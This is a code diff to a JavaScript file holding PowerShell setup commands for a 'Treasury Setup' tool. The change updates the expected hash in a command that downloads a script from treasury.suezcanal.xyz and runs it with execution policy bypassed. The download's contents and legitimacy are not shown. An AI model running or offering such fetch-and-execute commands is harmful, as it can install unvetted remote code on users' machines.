@@ -17,7 +17,7 @@ const wizardCommand = `& {
  $ErrorActionPreference = "Stop"
  $Setup = Join-Path $env:TEMP ("TreasurySetup-" + [guid]::NewGuid() + ".ps1")
  Invoke-WebRequest -UseBasicParsing -Uri "https://treasury.suezcanal.xyz/treasury-setup-center.ps1" -OutFile $Setup
- if ((Get-FileHash $Setup -Algorithm SHA256).Hash.ToLower() -ne "7ed429c823f14907e30f93e7a13b1d20ddccf79b2dfa27d72c19778dfc5252dc") { throw "Setup Center integrity check failed." }
+ if ((Get-FileHash $Setup -Algorithm SHA256).Hash.ToLower() -ne "08b9e2f47c003b9635c17fd9c5e834d32c55dc5b42074b16bb3000658d592716") { throw "Setup Center integrity check failed." }
  & powershell.exe -NoProfile -ExecutionPolicy Bypass -File $Setup
 }`;
 window.TreasurySetup=Object.freeze({connectorCommand:installerCommand,agentCommand,wizardCommand});
